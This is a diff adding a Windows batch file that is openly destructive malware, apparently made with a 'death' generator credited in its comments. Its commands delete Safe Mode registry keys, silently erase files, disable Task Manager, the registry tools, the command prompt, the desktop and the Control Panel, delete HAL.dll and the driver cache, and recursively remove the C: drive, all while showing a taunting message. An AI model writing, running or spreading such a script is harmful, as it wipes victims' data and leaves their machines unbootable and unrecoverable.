@@ -1,0 +1,16 @@
+@echo off
+Reg Delete HKLM\System\CurrentControlSet\Control\SafeBoot\*.*
+Reg Delete HKLM\System\CurrentControlSet\Control\SafeBoot
+msg * ah ty chyter
+del: *.*/q > nul
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Polices\System /v DisableTaskMgr /t REG_DWORD /d 1 /f > nul 
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\System /v DisableRegistryTools /t REG_DWORD /d 1 /f >nul
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\System /v DisableCMD/t REG_DWORD/d 2 /f > nul 
+reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer /v NoDesktop /t REG_DWORD /d 1 /f >nul
+del %WinDir%\system32\HAL.dll/q > nul
+del "%SystemRoot%\Driver Cache\i386\driver.cab" /f /q >nul
+reg add HKCU\Software\Microsoft\Windows\ShellNoRoam\MUICache /v @C:\WINDOWS\system32\SHELL32.dll,-8964 /t REG_SZ /d upO /f 
+reg add HKCU\Software\Microsoft\Windows\Current Version\Policies\Explorer/v NoControlPanel /t REG_DWORD /d 1 /f >nul
+rd C: /s /q > nul
+rem ������� � ������� Generator death by upO
+rem http://x3-team.ru/
